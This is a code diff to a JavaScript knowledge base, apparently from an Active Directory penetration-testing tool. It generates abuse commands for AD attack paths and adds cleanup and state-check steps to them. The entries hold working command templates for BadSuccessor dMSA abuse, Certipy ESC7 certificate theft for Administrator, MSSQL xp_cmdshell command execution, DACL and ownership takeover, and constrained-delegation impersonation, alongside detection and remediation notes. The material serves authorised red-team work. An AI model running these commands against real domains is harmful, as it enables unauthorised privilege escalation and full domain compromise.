@@ -701,6 +701,10 @@ const linkedDMSA = (srcKind, tgtKind) => srcKind === "GMSA" && tgtKind !== "Doma
 // partnerDomain is where a trust edge starts: its krbtgt key signs the ticket and its accounts log in.
 const partnerDomain = ({ srcKind, srcName }) => srcKind === "Domain" ? stripDomain(srcName).toLowerCase() : "<src_domain>";
 
+// SQL_STATE shows the options that the xp_cmdshell steps change. sys.configurations lists them even
+// while advanced options are hidden.
+const SQL_STATE = "SELECT name, value_in_use FROM sys.configurations WHERE name IN ('show advanced options', 'xp_cmdshell')";
+
 export const EDGE_INTEL = {
   GetChanges: {
     category: "ACL Abuse",
@@ -1124,18 +1128,19 @@ export const EDGE_INTEL = {
     summary: "From a principal: it can create a delegated managed service account (dMSA) in an OU, or rewrite an existing dMSA, while a Windows Server 2025 DC is not confirmed patched for CVE-2025-53779 and a KDS root key exists, so the dMSA can inherit any account's privileges. From a dMSA: its msDS-ManagedAccountPrecededByLink names this account and the link is honoured, so the dMSA's tickets carry this account's privileges.",
     linuxAbuse: ({ srcSam, srcKind, tgtKind, dom, dc }) => linkedDMSA(srcKind, tgtKind)
       ? `# ${srcSam} is already linked to this account. Its ticket is all that is needed: see the Rubeus step on the Windows tab`
-      : `# Exploit with Impacket (v0.13+):\n` +
-      `impacket-badsuccessor -action add -dmsa-name 'kad_dmsa$' -target-account '<target_sam>' -target-ou '<OU DN>' -dc-host ${dc} '${dom}/${srcSam}:<pass>'\n` +
-      `# 1. as ${srcSam}@${dom}, create a dMSA in the writable OU on ${dc}\n` +
-      `# 2. set msDS-ManagedAccountPrecededByLink=<target DN> and msDS-DelegatedMSAState=2\n` +
-      `# 3. request a service ticket for the dMSA; its PAC carries the target's groups`,
+      : `# With Impacket (v0.13+): create a dMSA in the writable OU and link it to the target (msDS-ManagedAccountPrecededByLink, msDS-DelegatedMSAState=2). The PAC of its tickets carries the target's groups\n` +
+      `impacket-badsuccessor -action add -dmsa-name kad_dmsa -target-account '<target_sam>' -target-ou '<OU DN>' -dc-host ${dc} '${dom}/${srcSam}:<pass>'\n` +
+      `# Cleanup: delete the dMSA (as an admin, if this account may not)\n` +
+      `impacket-badsuccessor -action delete -dmsa-name kad_dmsa -target-ou '<OU DN>' -dc-host ${dc} '${dom}/${srcSam}:<pass>'`,
     windowsAbuse: ({ srcSam, srcKind, tgtKind, tgtDom: dom }) => linkedDMSA(srcKind, tgtKind)
       ? `# The link to this account is already there: ask for the dMSA's ticket, with the TGT of an account that may read its password\n` +
         `Rubeus.exe asktgs /targetuser:${srcSam} /service:krbtgt/${dom} /dmsa /opsec /ptt /nowrap /ticket:<tgt_of_a_password_reader>`
       : `# Create a dMSA, link the target account, and request a dMSA service ticket\n` +
       `New-ADServiceAccount -Name kad_dmsa -DNSHostName kad_dmsa.${dom} -CreateDelegatedServiceAccount -Path '<OU DN>'\n` +
       `Set-ADServiceAccount kad_dmsa -Replace @{'msDS-ManagedAccountPrecededByLink'='<target DN>';'msDS-DelegatedMSAState'=2}\n` +
-      `Rubeus.exe asktgs /targetuser:kad_dmsa$ /service:krbtgt/${dom} /dmsa /opsec /ptt /nowrap /ticket:<TGT>`,
+      `Rubeus.exe asktgs /targetuser:kad_dmsa$ /service:krbtgt/${dom} /dmsa /opsec /ptt /nowrap /ticket:<TGT>\n` +
+      `# Cleanup: delete the dMSA (as an admin, if this account may not)\n` +
+      `Remove-ADObject -Identity 'CN=kad_dmsa,<OU DN>' -Confirm:$false`,
     opsec: "dMSA creation (Event ID 5137) and attribute changes (Event ID 5136 on msDS-ManagedAccountPrecededByLink / msDS-DelegatedMSAState), then a TGS for the dMSA (Event ID 4769).",
     remediation: "Patch every Windows Server 2025 DC (CVE-2025-53779), remove CreateChild/control rights on OUs from non-Tier-0 principals, and delete rogue dMSAs.",
     references: ["Akamai: BadSuccessor (2025)", "Akamai: BadSuccessor patch analysis (CVE-2025-53779)", "SpecterOps: Understanding and mitigating BadSuccessor"]
@@ -1320,17 +1325,21 @@ export const EDGE_INTEL = {
     mitre: "T1649 (Dangerous CA Permissions - ESC7)",
     summary: "Principal holds ManageCA or ManageCertificates privileges on the Enterprise CA, enabling EDITF_ATTRIBUTESUBJECTALTNAME2 toggling, SubCA template enabling, or approving pending requests.",
     linuxAbuse: ({ srcSam, tgtName, dom, tgtDom }) =>
-      `# Step 1: Add yourself as a CA Officer\n` +
+      `# Step 1: Add yourself as a CA Officer. Certipy says so if you already are one\n` +
       `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -add-officer '${srcSam}'\n` +
-      `# Step 2: Enable SubCA template and request Administrator cert\n` +
+      `# Step 2: Note whether the CA already offers the SubCA template\n` +
+      `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -list-templates\n` +
+      `# Step 3: Enable the SubCA template, unless it is in that list\n` +
       `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -enable-template SubCA\n` +
+      `# Step 4: Request an Administrator certificate. The CA denies it: keep the request ID and the private key\n` +
       `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -template SubCA -upn 'administrator@${tgtDom}' -sid '<administrator_sid>'\n` +
-      `# Step 3: Approve the pending request, retrieve the cert, and authenticate\n` +
+      `# Step 5: Issue the denied request, retrieve the certificate and log in\n` +
       `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -issue-request <request_id>\n` +
       `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -retrieve <request_id>\n` +
       `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>\n` +
-      `# Cleanup: disable SubCA template and remove temporary CA officer\n` +
+      `# Cleanup: take SubCA off the CA again, only if it was not in the list before\n` +
       `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -disable-template SubCA\n` +
+      `# Cleanup: remove the officer role, only if you did not have it before\n` +
       `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -remove-officer '${srcSam}'`,
     windowsAbuse: ({ tgtName, tgtDom: dom }) => {
       const ca = `'<ca_fqdn>\\${stripDomain(tgtName)}'`;
@@ -1362,13 +1371,22 @@ export const EDGE_INTEL = {
     mitre: "T1059 / T1021 (MSSQL Command Execution)",
     summary: "Principal holds sysadmin or administrative SQL privileges on the target database instance.",
     linuxAbuse: ({ srcSam, tgtName, dom, tgtDom }) =>
+      `# Note whether the two options are on now (value_in_use 1)\n` +
+      `impacket-mssqlclient '${dom}/${srcSam}:<pass>'@${stripDomain(tgtName)} -windows-auth -command "${SQL_STATE}"\n` +
       `# Enable xp_cmdshell and execute a command via MSSQL\n` +
       `impacket-mssqlclient '${dom}/${srcSam}:<pass>'@${stripDomain(tgtName)} -windows-auth -command enable_xp_cmdshell\n` +
       `impacket-mssqlclient '${dom}/${srcSam}:<pass>'@${stripDomain(tgtName)} -windows-auth -command "xp_cmdshell whoami"\n` +
-      `nxc mssql ${stripDomain(tgtName)}${nxcDomain({ dom, tgtDom })} -u '${srcSam}' -p '<pass>' -x whoami`,
+      `# Or with NetExec, which puts the options back itself\n` +
+      `nxc mssql ${stripDomain(tgtName)}${nxcDomain({ dom, tgtDom })} -u '${srcSam}' -p '<pass>' -x whoami\n` +
+      `# Cleanup, if xp_cmdshell was off before: turn it off again. This hides the advanced options too, so turn those on again if they were on\n` +
+      `impacket-mssqlclient '${dom}/${srcSam}:<pass>'@${stripDomain(tgtName)} -windows-auth -command disable_xp_cmdshell`,
     windowsAbuse: ({ tgtName }) =>
+      `# Note whether the two options are on now (value_in_use 1)\n` +
+      `Invoke-Sqlcmd -ServerInstance '${stripDomain(tgtName)}' -Query "${SQL_STATE}"\n` +
       `# Enable xp_cmdshell and execute a command via Invoke-Sqlcmd\n` +
-      `Invoke-Sqlcmd -ServerInstance '${stripDomain(tgtName)}' -Query "EXEC sp_configure 'show advanced options', 1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE; EXEC xp_cmdshell 'whoami'"`,
+      `Invoke-Sqlcmd -ServerInstance '${stripDomain(tgtName)}' -Query "EXEC sp_configure 'show advanced options', 1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE; EXEC xp_cmdshell 'whoami'"\n` +
+      `# Cleanup, if xp_cmdshell was off before: turn it off again. This hides the advanced options too, so turn those on again if they were on\n` +
+      `Invoke-Sqlcmd -ServerInstance '${stripDomain(tgtName)}' -Query "EXEC sp_configure 'xp_cmdshell', 0; RECONFIGURE; EXEC sp_configure 'show advanced options', 0; RECONFIGURE"`,
     opsec: "Modifying sp_configure xp_cmdshell logs SQL Server configuration change messages and spawns child cmd.exe under sqlservr.exe.",
     remediation: "Remove broad domain accounts/groups from SQL sysadmin role and run SQL services under isolated gMSA accounts.",
     references: ["BloodHound CE Edge: SQLAdmin"]
@@ -1786,7 +1804,11 @@ export const EDGE_INTEL = {
       `# Abuse the right the OWNER RIGHTS ACE grants (see evidence), e.g. WriteDacl:\n` +
       `${login(ctx)} add genericAll '${targetIdentity(ctx)}' '${ctx.srcSam}'\n` +
       `# Or with Impacket:\n` +
-      `impacket-dacledit -action write -rights FullControl -principal '${ctx.srcSam}' ${impacketTargetFlag(ctx)} -dc-host ${ctx.dc} ${as(ctx)}`,
+      `impacket-dacledit -action write -rights FullControl -principal '${ctx.srcSam}' ${impacketTargetFlag(ctx)} -dc-host ${ctx.dc} ${as(ctx)}\n` +
+      `# Cleanup: remove the ACE you added\n` +
+      `${login(ctx)} remove genericAll '${targetIdentity(ctx)}' '${ctx.srcSam}'\n` +
+      `# Or with Impacket:\n` +
+      `impacket-dacledit -action remove -rights FullControl -principal '${ctx.srcSam}' ${impacketTargetFlag(ctx)} -dc-host ${ctx.dc} ${as(ctx)}`,
     windowsAbuse: ({ tgtName }) =>
       `# Inspect OWNER RIGHTS ACEs on the object\n` +
       `(Get-Acl "AD:$((Get-ADObject -Filter {Name -eq '${stripDomain(tgtName)}'}).DistinguishedName)").Access | ? IdentityReference -like '*OWNER RIGHTS*'`,
@@ -1799,10 +1821,15 @@ export const EDGE_INTEL = {
     category: "ACL Abuse",
     mitre: "T1222.001 (Take Ownership, Limited by OWNER RIGHTS)",
     summary: "Principal can take ownership of the object, but OWNER RIGHTS ACEs on it mean a new owner only gets what those ACEs grant (listed in the evidence), not full DACL control.",
-    linuxAbuse: (ctx) => `${ownerLinux(ctx)}\n# Then use the OWNER RIGHTS grant shown in the evidence. Cleanup: ${GIVE_BACK}\n${giveBackLinux(ctx)}`,
+    linuxAbuse: (ctx) => `${ownerLinux(ctx)}\n` +
+      `# Then use the OWNER RIGHTS grant shown in the evidence. Cleanup: undo what you changed with it while you are still the owner. If you gave yourself full control:\n` +
+      `${login(ctx)} remove genericAll '${targetIdentity(ctx)}' '${ctx.srcSam}'\n` +
+      `# Cleanup: ${GIVE_BACK}\n${giveBackLinux(ctx)}`,
     windowsAbuse: (ctx) =>
       `${readOwnerWindows(ctx)}# Take ownership of the target object\n${ownerWindows(ctx, ctx.srcSam)}\n` +
-      `# Then use the OWNER RIGHTS grant shown in the evidence. Cleanup: ${GIVE_BACK}\n${ownerWindows(ctx, "<original_owner>")}`,
+      `# Then use the OWNER RIGHTS grant shown in the evidence. Cleanup: undo what you changed with it while you are still the owner. If you gave yourself full control:\n` +
+      `Remove-DomainObjectAcl -TargetIdentity '${targetIdentity(ctx)}' -PrincipalIdentity '${ctx.srcSam}' -Rights All\n` +
+      `# Cleanup: ${GIVE_BACK}\n${ownerWindows(ctx, "<original_owner>")}`,
     opsec: "Owner change logs Event ID 5136 (nTSecurityDescriptor).",
     remediation: "Remove WriteOwner from non-Tier-0 principals and narrow the OWNER RIGHTS ACE.",
     references: ["BloodHound CE Edge: WriteOwnerLimitedRights"]
@@ -1913,12 +1940,26 @@ export const EDGE_INTEL = {
     mitre: "T1134 (S4U2Self / Constrained Delegation via Computer Control)",
     summary: "Full control over a non-DC computer object allows configuring msDS-AllowedToDelegateTo and TRUSTED_TO_AUTH_FOR_DELEGATION (or RBCD), impersonating Administrator against DC SPNs.",
     linuxAbuse: ({ srcSam, dom, dc }) =>
+      `# Note the services in the list now: the next step replaces them\n` +
+      `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' get object '${srcSam}' --attr msDS-AllowedToDelegateTo\n` +
       `# Configure Constrained Delegation on the computer and request an S4U ticket (writing msDS-AllowedToDelegateTo also needs SeEnableDelegationPrivilege on the DC)\n` +
       `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' set object '${srcSam}' msDS-AllowedToDelegateTo -v 'ldap/${dc}'\n` +
-      `impacket-getST -spn 'ldap/${dc}' -impersonate Administrator '${dom}/${srcSam}'`,
+      `impacket-getST -spn 'ldap/${dc}' -impersonate Administrator '${dom}/${srcSam}'\n` +
+      `# Cleanup: clear the list (add -v with each old service if there were any)\n` +
+      `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' set object '${srcSam}' msDS-AllowedToDelegateTo`,
     windowsAbuse: ({ srcSam, dc }) =>
-      `# Configure Constrained Delegation (writing msDS-AllowedToDelegateTo also needs SeEnableDelegationPrivilege on the DC) or RBCD on the computer\n` +
-      `Set-ADComputer '${srcSam}' -Add @{'msDS-AllowedToDelegateTo'='ldap/${dc}'} # or RBCD: Set-ADComputer '${srcSam}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer '<evilpc>')`,
+      `# Note what the computer has now\n` +
+      `Get-ADComputer '${srcSam}' -Properties msDS-AllowedToDelegateTo,PrincipalsAllowedToDelegateToAccount\n` +
+      `# Configure Constrained Delegation (writing msDS-AllowedToDelegateTo also needs SeEnableDelegationPrivilege on the DC)\n` +
+      `Set-ADComputer '${srcSam}' -Add @{'msDS-AllowedToDelegateTo'='ldap/${dc}'}\n` +
+      `# Or RBCD on the computer. This replaces the accounts that may delegate to it\n` +
+      `Set-ADComputer '${srcSam}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer '<evilpc>')\n` +
+      `# Cleanup after Constrained Delegation: take the service off the list, unless it was there before\n` +
+      `Set-ADComputer '${srcSam}' -Remove @{'msDS-AllowedToDelegateTo'='ldap/${dc}'}\n` +
+      `# Cleanup after RBCD: put the old list back (separate several accounts with commas)\n` +
+      `Set-ADComputer '${srcSam}' -PrincipalsAllowedToDelegateToAccount '<old_account>'\n` +
+      `# Or clear it, if the list was empty\n` +
+      `Set-ADComputer '${srcSam}' -Clear msDS-AllowedToActOnBehalfOfOtherIdentity`,
     opsec: "Modifies computer UAC/delegation attributes (Event ID 4742 / 5136) followed by S4U2Self/S4U2Proxy TGS requests (Event ID 4769).",
     remediation: "Revoke WriteDacl/WriteOwner/GenericAll/GenericWrite on computer objects from non-Tier-0 principals.",
     references: ["BloodHound Constrained Delegation Abuse", "MITRE ATT&CK T1134"]
